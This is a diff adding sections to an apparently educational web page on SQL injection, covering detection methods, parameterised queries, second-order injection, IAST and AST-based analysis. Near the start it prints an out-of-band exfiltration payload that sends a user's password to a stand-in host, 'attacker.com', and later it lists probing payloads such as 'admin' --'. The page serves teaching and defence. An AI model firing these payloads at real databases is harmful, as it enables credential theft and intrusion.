+          <p class="text-sm text-slate-400 mt-2 leading-relaxed">Data is exfiltrated over a <strong class="text-white">different channel</strong> (DNS or HTTP request) when the database cannot return results directly in the HTTP response.</p>
+          <hr class="border-slate-700 my-4">
+          <div class="text-sm">
+            <span class="text-[#06b6d4] font-bold">DNS / HTTP Exfiltration</span>
+            <p class="text-slate-400 text-xs mt-0.5">The database performs a <code class="text-white">LOAD_FILE()</code> or <code class="text-white">xp_dirtree()</code> call to an attacker-controlled server, leaking data in the request:</p>
+            <div class="relative mt-3">
+              <div class="code-block text-xs !p-3">
+                <span class="kw">LOAD_FILE</span>(<span class="str">CONCAT(</span><br>
+                &nbsp;&nbsp;<span class="str">'\\\\'</span>,<br>
+                &nbsp;&nbsp;(<span class="kw">SELECT</span> <span class="var">password</span><br>
+                &nbsp;&nbsp;&nbsp;<span class="kw">FROM</span> <span class="var">users</span><br>
+                &nbsp;&nbsp;&nbsp;<span class="kw">WHERE</span> <span class="var">id</span>=1),<br>
+                &nbsp;&nbsp;<span class="str">'.attacker.com\\file'</span><br>
+                ))
+              </div>
+              <button class="copy-btn" data-copy="code-oast">&#128203; Copy</button>
+            </div>
+          </div>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <!-- ════════════════════ SECTION 4 — DETECTION METHODS ════════════════════ -->
+  <section id="detection" class="max-w-6xl mx-auto px-4 py-20 md:py-28 fade-in">
+    <div class="text-center mb-14">
+      <span class="text-xs font-bold tracking-[.2em] uppercase text-[#06b6d4]">Section 04</span>
+      <h2 class="text-3xl md:text-4xl font-bold text-white mt-2">Detection Methods</h2>
+      <p class="text-slate-400 mt-2 max-w-xl mx-auto">A modern SQLi detection strategy blends three complementary approaches.</p>
+    </div>
+
+    <div class="grid md:grid-cols-3 gap-6">
+
+      <!-- Col 1 – SAST -->
+      <div class="bg-slate-800/40 border border-slate-700/60 rounded-2xl p-6 text-center hover:border-[#06b6d4]/40 transition">
+        <div class="w-14 h-14 rounded-2xl bg-cyan-500/10 flex items-center justify-center mx-auto mb-4">
+          <svg class="w-7 h-7 text-[#06b6d4]" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><path d="M10 20l4-16m4 4l4 4-4 4M6 16l-4-4 4-4"/></svg>
+        </div>
+        <h3 class="text-lg font-bold text-white">Source Code Review <span class="text-xs text-slate-500 font-normal">(SAST)</span></h3>
+        <p class="text-sm text-slate-400 mt-2">Static Analysis Security Testing scans source code without executing it.</p>
+        <ul class="mt-4 text-xs text-left space-y-2 text-slate-400">
+          <li class="flex items-start gap-2">
+            <span class="text-[#06b6d4] mt-0.5">&#9656;</span>
+            <span><strong class="text-white">Taint Analysis</strong> — tracks untrusted user input from entry points (<code class="text-[#22c55e]">$_GET</code>, <code class="text-[#22c55e]">$_POST</code>) down to query execution <strong class="text-white">sinks</strong>.</span>
+          </li>
+          <li class="flex items-start gap-2">
+            <span class="text-[#06b6d4] mt-0.5">&#9656;</span>
+            <span><strong class="text-white">Pattern Matching</strong> — flags dangerous patterns like string concatenation inside <code class="text-[#22c55e]">->query()</code> or <code class="text-[#22c55e]">mysqli_query()</code>.</span>
+          </li>
+        </ul>
+        <div class="mt-4 text-xs text-slate-500 bg-slate-800/60 rounded-lg p-3 border border-slate-700">
+          <span class="text-slate-400">Tools:</span> RIPS, SonarQube, Semgrep, Phan, Psalm
+        </div>
+      </div>
+
+      <!-- Col 2 – Fuzzing -->
+      <div class="bg-slate-800/40 border border-slate-700/60 rounded-2xl p-6 text-center hover:border-[#22c55e]/40 transition">
+        <div class="w-14 h-14 rounded-2xl bg-green-500/10 flex items-center justify-center mx-auto mb-4">
+          <svg class="w-7 h-7 text-[#22c55e]" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><path d="M14 10l-2 1m0 0l-2-1m2 1v2.5M20 7l-2 1m2-1l-2-1m2 1v2.5M14 4l-2-1-2 1M4 7l2-1M4 7l2 1M4 7v2.5M12 21l-2-1m2 1l2-1m-2 1v-2.5M6 18l-2-1v-2.5M18 18l2-1v-2.5"/></svg>
+        </div>
+        <h3 class="text-lg font-bold text-white">Manual External Testing <span class="text-xs text-slate-500 font-normal">(Fuzzing)</span></h3>
+        <p class="text-sm text-slate-400 mt-2">A penetration tester probes live endpoints with crafted payloads to observe behaviour.</p>
+        <ul class="mt-4 text-xs text-left space-y-2 text-slate-400">
+          <li class="flex items-start gap-2">
+            <span class="text-[#22c55e] mt-0.5">&#9656;</span>
+            <span><strong class="text-white">Syntax Probing</strong> — inject <code class="text-white">'</code>, <code class="text-white">"</code>, <code class="text-white">)</code> to trigger syntax errors that leak database info.</span>
+          </li>
+          <li class="flex items-start gap-2">
+            <span class="text-[#22c55e] mt-0.5">&#9656;</span>
+            <span><strong class="text-white">Math Logic</strong> — send <code class="text-white">?id=6-1</code>. If the page returns the record for <code class="text-white">id=5</code>, the input is evaluated as SQL.</span>
+          </li>
+          <li class="flex items-start gap-2">
+            <span class="text-[#22c55e] mt-0.5">&#9656;</span>
+            <span><strong class="text-white">Logic Comparisons</strong> — test <code class="text-white">AND 1=1</code> vs <code class="text-white">AND 1=2</code> and compare page content or timing.</span>
+          </li>
+        </ul>
+      </div>
+
+      <!-- Col 3 – DAST -->
+      <div class="bg-slate-800/40 border border-slate-700/60 rounded-2xl p-6 text-center hover:border-[#06b6d4]/40 transition">
+        <div class="w-14 h-14 rounded-2xl bg-cyan-500/10 flex items-center justify-center mx-auto mb-4">
+          <svg class="w-7 h-7 text-[#06b6d4]" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><path d="M9.75 17L9 20l-1 1h8l-1-1-.75-3M3 13h18M5 17h14a2 2 0 002-2V5a2 2 0 00-2-2H5a2 2 0 00-2 2v10a2 2 0 002 2z"/></svg>
+        </div>
+        <h3 class="text-lg font-bold text-white">DAST Scanning <span class="text-xs text-slate-500 font-normal">(Black-Box)</span></h3>
+        <p class="text-sm text-slate-400 mt-2">Dynamic Analysis Security Testing attacks the running application from the outside, just like a real attacker.</p>
+        <ul class="mt-4 text-xs text-left space-y-2 text-slate-400">
+          <li class="flex items-start gap-2">
+            <span class="text-[#06b6d4] mt-0.5">&#9656;</span>
+            <span><strong class="text-white">Crawling</strong> — automatically discovers all pages, forms, query parameters, and API endpoints.</span>
+          </li>
+          <li class="flex items-start gap-2">
+            <span class="text-[#06b6d4] mt-0.5">&#9656;</span>
+            <span><strong class="text-white">Payload Matrix</strong> — fires hundreds of payload variants against every input and monitors responses for error signatures, timing differences, and content changes.</span>
+          </li>
+        </ul>
+        <div class="mt-4 text-xs text-slate-500 bg-slate-800/60 rounded-lg p-3 border border-slate-700">
+          <span class="text-slate-400">Tools:</span> Burp Suite, OWASP ZAP, Acunetix, Netsparker
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <!-- ════════════════════ SECTION 5 — THE ABSOLUTE SOLUTION ════════════════════ -->
+  <section id="solution" class="relative py-20 md:py-28 overflow-hidden fade-in">
+    <!-- Background accent -->
+    <div class="absolute inset-0 bg-gradient-to-br from-[#22c55e]/[.04] via-transparent to-[#06b6d4]/[.04] pointer-events-none"></div>
+    <div class="absolute inset-0 bg-[#0a1628]/80 pointer-events-none"></div>
+
+    <div class="relative z-10 max-w-6xl mx-auto px-4">
+      <div class="text-center mb-14">
+        <span class="text-xs font-bold tracking-[.2em] uppercase text-[#22c55e]">Section 05</span>
+        <h2 class="text-3xl md:text-4xl font-bold text-white mt-2">
+          The Absolute Solution:
+          <span class="text-[#22c55e]">Parameterised Queries</span>
+        </h2>
+        <p class="text-slate-400 mt-2 max-w-xl mx-auto">The only reliable defence that completely eliminates the semantic ambiguity between code and data in SQL.</p>
+      </div>
+
+      <!-- 3-step process -->
+      <div class="flex flex-col md:flex-row items-start gap-4 md:gap-0">
+
+        <!-- Step 1 -->
+        <div class="flex-1 bg-[#0f172a] border border-[#22c55e]/30 rounded-2xl p-6 glow-border-green">
+          <div class="flex items-center gap-3 mb-3">
+            <span class="w-8 h-8 rounded-full bg-[#22c55e] text-[#0f172a] font-bold text-sm flex items-center justify-center">1</span>
+            <h4 class="text-white font-bold">Send Query Layout</h4>
+          </div>
+          <p class="text-sm text-slate-400 leading-relaxed">Write the SQL statement with <strong class="text-white">placeholders</strong> (<code class="text-[#22c55e]">?</code> or <code class="text-[#22c55e]">:username</code>) instead of embedding user data directly.</p>
+          <div class="code-block text-xs !p-3 mt-3">
+            <span class="kw">$stmt</span> = <span class="var">$db</span>-><span class="kw">prepare</span>(<br>
+            &nbsp;&nbsp;<span class="str">"SELECT * FROM users</span><br>
+            <span class="str">&nbsp;&nbsp;&nbsp;WHERE username = <span class="hl">:username</span></span><br>
+            <span class="str">&nbsp;&nbsp;&nbsp;AND password = <span class="hl">:password</span>"</span><br>
+            );
+          </div>
+          <button class="copy-btn" data-copy="code-step1">&#128203; Copy</button>
+        </div>
+
+        <!-- Connector arrow -->
+        <div class="step-connector relative">
+          <svg class="w-6 h-6 text-[#22c55e] absolute -top-3 left-1/2 -translate-x-1/2 md:hidden" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><path d="M19 14l-7 7m0 0l-7-7m7 7V3"/></svg>
+          <svg class="w-6 h-6 text-[#22c55e] hidden md:block mx-auto mt-2" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><path d="M5 12h14M12 5l7 7-7 7"/></svg>
+        </div>
+
+        <!-- Step 2 -->
+        <div class="flex-1 bg-[#0f172a] border border-[#06b6d4]/30 rounded-2xl p-6">
+          <div class="flex items-center gap-3 mb-3">
+            <span class="w-8 h-8 rounded-full bg-[#06b6d4] text-[#0f172a] font-bold text-sm flex items-center justify-center">2</span>
+            <h4 class="text-white font-bold">Pre-Compile &amp; Lock</h4>
+          </div>
+          <p class="text-sm text-slate-400 leading-relaxed">The database <strong class="text-white">pre-compiles</strong> the query, fixing the SQL structure in memory. Placeholders are locked as data positions — no injection can alter the command grammar.</p>
+          <div class="mt-3 text-xs text-slate-500 bg-slate-800/40 rounded-lg p-3 border border-slate-700 text-center">
+            &#128274; SQL structure is <strong class="text-white">fixed</strong> — no payload can break out
+          </div>
+        </div>
+
+        <!-- Connector arrow -->
+        <div class="step-connector relative">
+          <svg class="w-6 h-6 text-[#06b6d4] absolute -top-3 left-1/2 -translate-x-1/2 md:hidden" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><path d="M19 14l-7 7m0 0l-7-7m7 7V3"/></svg>
+          <svg class="w-6 h-6 text-[#06b6d4] hidden md:block mx-auto" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><path d="M5 12h14M12 5l7 7-7 7"/></svg>
+        </div>
+
+        <!-- Step 3 -->
+        <div class="flex-1 bg-[#0f172a] border border-[#22c55e]/30 rounded-2xl p-6 glow-border-green">
+          <div class="flex items-center gap-3 mb-3">
+            <span class="w-8 h-8 rounded-full bg-[#22c55e] text-[#0f172a] font-bold text-sm flex items-center justify-center">3</span>
+            <h4 class="text-white font-bold">Pass Data Separately</h4>
+          </div>
+          <p class="text-sm text-slate-400 leading-relaxed">The application sends the user values <strong class="text-white">separately from the query</strong>. The database inserts them as raw literals — they are <em class="text-[#22c55e] not-italic">never</em> interpreted as SQL keywords.</p>
+          <div class="code-block text-xs !p-3 mt-3">
+            <span class="var">$stmt</span>-><span class="kw">bindParam</span>(<span class="str">':username'</span>, <span class="var">$username</span>);<br>
+            <span class="var">$stmt</span>-><span class="kw">bindParam</span>(<span class="str">':password'</span>, <span class="var">$password</span>);<br>
+            <span class="var">$stmt</span>-><span class="kw">execute</span>();
+          </div>
+          <button class="copy-btn" data-copy="code-step3">&#128203; Copy</button>
+        </div>
+      </div>
+
+      <!-- Concluding statement -->
+      <div class="mt-12 text-center max-w-2xl mx-auto bg-[#22c55e]/10 border border-[#22c55e]/30 rounded-2xl p-6 glow-border-green">
+        <p class="text-lg md:text-xl font-bold text-[#22c55e]">
+          &#9889; Parameterised queries render SQL Injection <span class="text-white">structurally impossible</span>.
+        </p>
+        <p class="text-sm text-slate-400 mt-2 leading-relaxed">
+          No amount of quote trickery, comment injection, or UNION manipulation can alter the
+          pre-compiled command grammar. The database knows <em class="text-white not-italic">exactly</em> where code ends
+          and data begins — and it enforces that boundary at the engine level.
+        </p>
+      </div>
+    </div>
+  </section>
+
+  <!-- ═══════════════════════════════════════════════════════════════════════
+       ADVANCED METHODOLOGIES DIVIDER
+       ═══════════════════════════════════════════════════════════════════════ -->
+  <div class="py-16 fade-in">
+    <div class="divider-advanced">
+      <span class="text-xs font-bold tracking-[.3em] uppercase text-[#22c55e]">Advanced Methodologies</span>
+    </div>
+    <p class="text-center text-xs text-slate-500 mt-2">Enterprise-grade detection &amp; analysis techniques</p>
+  </div>
+
+  <!-- ════════════════════ SECTION 6 — IAST ════════════════════ -->
+  <section id="iast" class="max-w-6xl mx-auto px-4 py-20 md:py-28 fade-in">
+    <div class="text-center mb-14">
+      <span class="text-xs font-bold tracking-[.2em] uppercase text-[#06b6d4]">Section 06</span>
+      <h2 class="text-3xl md:text-4xl font-bold text-white mt-2">Beyond Standard Testing <span class="text-[#22c55e]">(IAST)</span></h2>
+      <p class="text-slate-400 mt-2 max-w-xl mx-auto">Interactive Application Security Testing — an agent that lives inside the runtime and observes every query.</p>
+    </div>
+
+    <!-- Architecture diagram -->
+    <div class="flex flex-col md:flex-row items-center justify-center gap-2 md:gap-4 mb-12">
+      <div class="arch-box">
+        <svg class="w-8 h-8 mx-auto mb-2 text-[#06b6d4]" fill="none" stroke="currentColor" stroke-width="1.8" viewBox="0 0 24 24"><path d="M12 15v2m-6 4h12a2 2 0 002-2v-6a2 2 0 00-2-2H6a2 2 0 00-2 2v6a2 2 0 002 2zm10-10V7a4 4 0 00-8 0v4h8z"/></svg>
+        <span class="text-xs text-white font-bold">User / Scanner</span>
+        <span class="block text-[10px] text-slate-500 mt-1">HTTP requests</span>
+      </div>
+      <span class="arch-arrow">&rarr;</span>
+
+      <div class="arch-box border-[#22c55e]/40 glow-border-green flex-1 max-w-sm">
+        <svg class="w-8 h-8 mx-auto mb-2 text-[#22c55e]" fill="none" stroke="currentColor" stroke-width="1.8" viewBox="0 0 24 24"><path d="M10 20l4-16m4 4l4 4-4 4M6 16l-4-4 4-4"/></svg>
+        <span class="text-xs text-white font-bold">Web App Runtime</span>
+        <span class="block mt-2"><span class="arch-agent-badge">&#9670; IAST AGENT</span></span>
+        <span class="block text-[10px] text-slate-500 mt-1">Instrumented JVM / .NET / PHP</span>
+      </div>
+      <span class="arch-arrow">&rarr;</span>
+
+      <div class="arch-box">
+        <svg class="w-8 h-8 mx-auto mb-2 text-[#06b6d4]" fill="none" stroke="currentColor" stroke-width="1.8" viewBox="0 0 24 24"><path d="M4 7v10c0 2.21 3.582 4 8 4s8-1.79 8-4V7M4 7c0 2.21 3.582 4 8 4s8-1.79 8-4M4 7c0-2.21 3.582-4 8-4s8 1.79 8 4"/></svg>
+        <span class="text-xs text-white font-bold">Database</span>
+        <span class="block text-[10px] text-slate-500 mt-1">MySQL / MSSQL / PG</span>
+      </div>
+    </div>
+
+    <!-- Explanation -->
+    <div class="grid md:grid-cols-2 gap-6 mb-8">
+      <div class="bg-slate-800/40 border border-slate-700/60 rounded-2xl p-6">
+        <h3 class="text-sm font-bold text-white flex items-center gap-2">
+          <span class="text-[#22c55e]">&#9654;</span> Runtime Instrumentation
+        </h3>
+        <p class="text-sm text-slate-400 mt-3 leading-relaxed">
+          Unlike DAST which operates outside the application, an IAST agent is deployed <strong class="text-white">inside</strong>
+          the application server. It monitors memory objects, string concatenation events, and data flow
+          <em class="text-[#06b6d4] not-italic">as the code executes</em>.
+        </p>
+        <p class="text-sm text-slate-400 mt-3 leading-relaxed">
+          When user-controlled data enters a string that is then passed to a query execution function,
+          the agent flags the exact code path — including the line number and call stack — with no
+          need to trigger an actual SQL error in the response.
+        </p>
+      </div>
+
+      <div class="bg-slate-800/40 border border-slate-700/60 rounded-2xl p-6">
+        <h3 class="text-sm font-bold text-white flex items-center gap-2">
+          <span class="text-[#22c55e]">&#9654;</span> Taint Propagation
+        </h3>
+        <p class="text-sm text-slate-400 mt-3 leading-relaxed">
+          The agent tracks every transformation the input goes through: trimming, escaping, encoding,
+          concatenation, and substitution. If at any point the taint flag reaches a <strong class="text-white">sink</strong>
+          (e.g. <code class="text-[#22c55e]">PDO::query()</code>, <code class="text-[#22c55e]">mysqli_query()</code>),
+          a vulnerability is reported with full data provenance.
+        </p>
+        <div class="mt-4 text-xs text-slate-500 bg-slate-800/60 rounded-lg p-3 border border-slate-700">
+          <span class="text-slate-400">Examples:</span> Contrast Assess, Hdiv, Seeker, Checkmarx IAST
+        </div>
+      </div>
+    </div>
+
+    <!-- Zero False Positives callout -->
+    <div class="max-w-2xl mx-auto bg-[#22c55e]/10 border border-[#22c55e]/40 rounded-2xl p-6 text-center glow-border-green">
+      <span class="text-2xl">&#9989;</span>
+      <p class="text-lg font-bold text-[#22c55e] mt-1">Zero False Positives</p>
+      <p class="text-sm text-slate-400 mt-1 leading-relaxed">
+        Because IAST observes the <strong class="text-white">actual execution path</strong> with real data,
+        it eliminates the guesswork of black-box fuzzing. Every alert is backed by a confirmed
+        code path where untrusted data reaches a SQL execution sink — no manual triage required.
+      </p>
+    </div>
+  </section>
+
+  <!-- ════════════════════ SECTION 7 — SECOND-ORDER SQLi ════════════════════ -->
+  <section id="second-order" class="bg-slate-900/60 border-y border-slate-800 py-20 md:py-28 fade-in">
+    <div class="max-w-6xl mx-auto px-4">
+      <div class="text-center mb-14">
+        <span class="text-xs font-bold tracking-[.2em] uppercase text-[#06b6d4]">Section 07</span>
+        <h2 class="text-3xl md:text-4xl font-bold text-white mt-2">Second-Order SQL Injection <span class="text-[#22c55e]">(The Time Delay Trap)</span></h2>
+        <p class="text-slate-400 mt-2 max-w-xl mx-auto">The payload is stored safely today and detonates silently tomorrow.</p>
+      </div>
+
+      <!-- 4-step timeline -->
+      <div class="timeline-wrap max-w-2xl mx-auto">
+
+        <div class="timeline-step">
+          <div class="timeline-dot bg-green-500/20 text-[#22c55e] border border-[#22c55e]/30">1</div>
+          <div class="timeline-body">
+            <h4 class="text-sm font-bold text-white">Register</h4>
+            <p class="text-xs text-slate-400 mt-1">User submits username: <code class="text-[#22c55e]">admin' --</code></p>
+            <p class="text-xs text-slate-500">The application uses a <strong class="text-white">parameterised query</strong> to insert it. The payload is stored as a harmless string literal.</p>
+            <div class="code-block text-[.65rem] !p-2 mt-2">
+              <span class="kw">$stmt</span> = <span class="var">$db</span>-><span class="kw">prepare</span>(<span class="str">"INSERT INTO users (username) VALUES (:u)"</span>);<br>
+              <span class="var">$stmt</span>-><span class="kw">execute</span>([<span class="str">'u'</span> => <span class="str">"admin' --"</span>]); <span class="cm">// stored safe</span>
+            </div>
+          </div>
+        </div>
+
+        <div class="timeline-step">
+          <div class="timeline-dot bg-slate-700/60 text-slate-400 border border-slate-600/40">2</div>
+          <div class="timeline-body">
+            <h4 class="text-sm font-bold text-white">Database Storage</h4>
+            <p class="text-xs text-slate-400 mt-1">The database holds the literal value <code class="text-white">admin' --</code> in a row. At this stage, no injection has occurred — the data is inert.</p>
+            <div class="flex items-center gap-3 mt-2 text-xs text-slate-500 bg-slate-800/40 rounded-lg p-2.5 border border-slate-700">
+              <svg class="w-5 h-5 text-[#06b6d4] flex-shrink-0" fill="none" stroke="currentColor" stroke-width="1.8" viewBox="0 0 24 24"><path d="M4 7v10c0 2.21 3.582 4 8 4s8-1.79 8-4V7M4 7c0 2.21 3.582 4 8 4s8-1.79 8-4M4 7c0-2.21 3.582-4 8-4s8 1.79 8 4"/></svg>
+              <span><span class="text-white">users</span> table — row safely committed</span>
+            </div>
+          </div>
+        </div>
+
+        <div class="timeline-step">
+          <div class="timeline-dot bg-amber-500/20 text-amber-400 border border-amber-500/30">3</div>
+          <div class="timeline-body">
+            <h4 class="text-sm font-bold text-white">Admin Dashboard Pulls Data</h4>
+            <p class="text-xs text-slate-400 mt-1">An internal page reads the stored value and builds a query using <strong class="text-white">unsafe concatenation</strong>:</p>
+            <div class="code-block text-[.65rem] !p-2 mt-2">
+              <span class="var">$username</span> = <span class="var">$row</span>[<span class="str">'username'</span>]; <span class="cm">// "admin' --"</span><br>
+              <span class="var">$sql</span> = <span class="str">"SELECT * FROM activity WHERE user = '<span class="hl">$username</span>'"</span>;<br>
+              <span class="kw">$db</span>-><span class="kw">query</span>(<span class="var">$sql</span>); <span class="cm">// &#9888; now the payload is alive</span>
+            </div>
+          </div>
+        </div>
+
+        <div class="timeline-step">
+          <div class="timeline-dot bg-red-500/20 text-red-400 border border-red-500/30">4</div>
+          <div class="timeline-body">
+            <h4 class="text-sm font-bold text-white">Activation</h4>
+            <p class="text-xs text-slate-400 mt-1">The single quote inside <code class="text-white">admin' --</code> breaks out of the string context and comments out the rest of the query:</p>
+            <div class="code-block text-[.65rem] !p-2 mt-2">
+              <span class="kw">SELECT</span> * <span class="kw">FROM</span> activity <span class="kw">WHERE</span> user = <span class="str">'admin'</span> <span class="hl">--'</span>
+            </div>
+            <p class="text-xs text-red-400 mt-2 font-semibold">&#9888; The injection fires hours, days, or weeks after the initial input.</p>
+          </div>
+        </div>
+      </div>
+
+      <!-- Warning / Solution -->
+      <div class="max-w-2xl mx-auto mt-10 bg-red-900/20 border border-red-800/40 rounded-2xl p-6">
+        <div class="flex items-start gap-3">
+          <span class="text-xl flex-shrink-0">&#9888;&#65039;</span>
+          <div>
+            <h4 class="text-sm font-bold text-red-400">The Solution: Data Lineage &amp; Dynamic Taint Tracking</h4>
+            <p class="text-xs text-slate-400 mt-2 leading-relaxed">
+              Static analysis alone cannot detect second-order SQLi because the payload crosses
+              a <strong class="text-white">trust boundary</strong> (database read). Only <strong class="text-white">dynamic taint tracking</strong>
+              or <strong class="text-white">data lineage</strong> systems that flag values originating from user input
+              — even after storage and retrieval — can identify this class of vulnerability.
+              Every query execution must use parameterised bindings regardless of whether the
+              source appears to be an internal column or an external user.
+            </p>
+          </div>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <!-- ════════════════════ SECTION 8 — ADVANCED DISCOVERY FRAMEWORKS ════════════════════ -->
+  <section id="frameworks" class="max-w-6xl mx-auto px-4 py-20 md:py-28 fade-in">
+    <div class="text-center mb-14">
+      <span class="text-xs font-bold tracking-[.2em] uppercase text-[#06b6d4]">Section 08</span>
+      <h2 class="text-3xl md:text-4xl font-bold text-white mt-2">Advanced Discovery Frameworks</h2>
+      <p class="text-slate-400 mt-2 max-w-xl mx-auto">Modern research-driven techniques for uncovering injection points that traditional scanners miss.</p>
+    </div>
+
+    <div class="grid md:grid-cols-3 gap-6">
+
+      <!-- Card 1 — CPG -->
+      <div class="expand-card">
+        <div class="expand-trigger">
+          <div class="flex items-start gap-3 min-w-0">
+            <div class="w-10 h-10 rounded-xl bg-cyan-500/10 flex items-center justify-center flex-shrink-0">
+              <svg class="w-5 h-5 text-[#06b6d4]" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><path d="M4 7h16M4 12h16M4 17h16"/><circle cx="7" cy="7" r="1"/><circle cx="12" cy="12" r="1"/><circle cx="7" cy="17" r="1"/></svg>
+            </div>
+            <div class="min-w-0">
+              <h3 class="text-sm font-bold text-white">Code Property Graphs <span class="text-xs text-slate-500 font-normal">(CPG)</span></h3>
+              <p class="text-xs text-slate-400 mt-0.5">Joins AST, CFG, and data-flow into a single traversable graph structure.</p>
+            </div>
+          </div>
+          <span class="expand-icon">&#9660;</span>
+        </div>
+        <div class="expand-body">
+          <div>
+            <div class="pt-3 text-xs text-slate-400 leading-relaxed space-y-2">
+              <p>CPGs combine the <strong class="text-white">Abstract Syntax Tree</strong> (AST), <strong class="text-white">Control Flow Graph</strong> (CFG), and <strong class="text-white">Program Dependence Graph</strong> (PDG) into a singular property graph stored in <strong class="text-white">Neo4j</strong>.</p>
+              <p>Analysts write Cypher queries to trace data flows across microservice boundaries, flagging SQLi paths that span multiple services, databases, and message queues.</p>
+              <div class="bg-slate-800/40 border border-slate-700 rounded-lg p-2.5">
+                <span class="text-[#22c55e]">Why it is Considered Advanced:</span>
+                <span class="text-slate-500"> CPGs enable cross-function, cross-service taint analysis at a scale impossible with regex-based SAST.</span>
+              </div>
+            </div>
+          </div>
+        </div>
+      </div>
+
+      <!-- Card 2 — Differential Fuzzing -->
+      <div class="expand-card">
+        <div class="expand-trigger">
+          <div class="flex items-start gap-3 min-w-0">
+            <div class="w-10 h-10 rounded-xl bg-green-500/10 flex items-center justify-center flex-shrink-0">
+              <svg class="w-5 h-5 text-[#22c55e]" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><circle cx="11" cy="11" r="7"/><path d="M21 21l-4.35-4.35"/></svg>
+            </div>
+            <div class="min-w-0">
+              <h3 class="text-sm font-bold text-white">Differential Fuzzing</h3>
+              <p class="text-xs text-slate-400 mt-0.5">Analyses micro-adjustments in byte-level responses across payload pairs.</p>
+            </div>
+          </div>
+          <span class="expand-icon">&#9660;</span>
+        </div>
+        <div class="expand-body">
+          <div>
+            <div class="pt-3 text-xs text-slate-400 leading-relaxed space-y-2">
+              <p>Instead of looking for error strings, differential fuzzing sends carefully paired payloads (e.g. <code class="text-white">1=1</code> vs <code class="text-white">1=2</code>) and compares the <strong class="text-white">exact byte output</strong> of the server.</p>
+              <p>If the two response bodies differ by more than a trivial margin, the input is being evaluated as SQL — even when no error message is emitted. Tools can detect blind injection with statistical confidence.</p>
+              <div class="bg-slate-800/40 border border-slate-700 rounded-lg p-2.5">
+                <span class="text-[#22c55e]">Why it is Considered Advanced:</span>
+                <span class="text-slate-500"> It works against completely blind targets where no content or timing difference is visible to the human eye.</span>
+              </div>
+            </div>
+          </div>
+        </div>
+      </div>
+
+      <!-- Card 3 — Database Telemetry -->
+      <div class="expand-card">
+        <div class="expand-trigger">
+          <div class="flex items-start gap-3 min-w-0">
+            <div class="w-10 h-10 rounded-xl bg-cyan-500/10 flex items-center justify-center flex-shrink-0">
+              <svg class="w-5 h-5 text-[#06b6d4]" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><path d="M4 7v10c0 2.21 3.582 4 8 4s8-1.79 8-4V7M4 7c0 2.21 3.582 4 8 4s8-1.79 8-4M4 7c0-2.21 3.582-4 8-4s8 1.79 8 4"/></svg>
+            </div>
+            <div class="min-w-0">
+              <h3 class="text-sm font-bold text-white">Database Telemetry Auditing</h3>
+              <p class="text-xs text-slate-400 mt-0.5">Reads the database's own query log to identify anomalous SQL structures.</p>
+            </div>
+          </div>
+          <span class="expand-icon">&#9660;</span>
+        </div>
+        <div class="expand-body">
+          <div>
+            <div class="pt-3 text-xs text-slate-400 leading-relaxed space-y-2">
+              <p>MySQL's <strong class="text-white">general query log</strong>, PostgreSQL's <code class="text-white">log_statement</code>, or SQL Server's Extended Events capture every SQL string the database executes — including injected queries.</p>
+              <p>By replaying the log through a detection engine, security teams can identify malicious patterns post-mortem or in near-real-time, catching both successful attacks and probing attempts.</p>
+              <div class="bg-slate-800/40 border border-slate-700 rounded-lg p-2.5">
+                <span class="text-[#22c55e]">Why it is Considered Advanced:</span>
+                <span class="text-slate-500"> It looks behind the application layer — the database itself becomes the sensor, capturing attacks that bypass every application-level control.</span>
+              </div>
+            </div>
+          </div>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <!-- ════════════════════ SECTION 9 — AST MATCHING ════════════════════ -->
+  <section id="ast" class="bg-slate-900/60 border-y border-slate-800 py-20 md:py-28 fade-in">
+    <div class="max-w-6xl mx-auto px-4">
+      <div class="text-center mb-14">
+        <span class="text-xs font-bold tracking-[.2em] uppercase text-[#06b6d4]">Section 09</span>
+        <h2 class="text-3xl md:text-4xl font-bold text-white mt-2">Behavioral &amp; Semantic Analysis <span class="text-[#22c55e]">(AST Matching)</span></h2>
+        <p class="text-slate-400 mt-2 max-w-xl mx-auto">The Syntax Tree Shift — detecting injection by comparing parse-tree structure before and after input substitution.</p>
+      </div>
+
+      <div class="grid md:grid-cols-2 gap-6">
+
+        <!-- Left — Normal AST -->
+        <div class="ast-box">
+          <div class="flex items-center gap-2 mb-4">
+            <span class="w-6 h-6 rounded bg-green-500/20 flex items-center justify-center text-green-400 text-xs font-bold">&#10003;</span>
+            <h3 class="text-sm font-bold text-white">Normal AST</h3>
+          </div>
+          <div class="text-xs font-mono leading-loose text-slate-300">
+            <div class="node bg-green-900/30 text-green-300 border border-green-700/40">SELECT</div><br>
+            &nbsp;&nbsp;<span class="text-slate-600">&#9492;</span> <span class="text-slate-400">TargetList</span><br>
+            &nbsp;&nbsp;&nbsp;&nbsp;<span class="text-slate-600">&#9492;</span> <span class="text-slate-400">ColumnRef</span> <span class="text-white">*</span><br>
+            &nbsp;&nbsp;<span class="text-slate-600">&#9492;</span> <span class="text-slate-400">RelationExpr</span> <span class="text-white">users</span><br>
+            &nbsp;&nbsp;<span class="text-slate-600">&#9492;</span> <span class="text-slate-400">WhereClause</span><br>
+            &nbsp;&nbsp;&nbsp;&nbsp;<span class="text-slate-600">&#9492;</span> <span class="text-slate-400">Comparison</span><br>
+            &nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;<span class="text-slate-600">&#9492;</span> ColumnRef <span class="text-white">username</span><br>
+            &nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;<span class="text-slate-600">&#9492;</span> Operator <span class="text-[#06b6d4]">=</span><br>
+            &nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;<span class="text-slate-600">&#9492;</span> <span class="node bg-green-900/20 text-green-300 border border-green-800/30">Literal 'john_doe'</span>
+          </div>
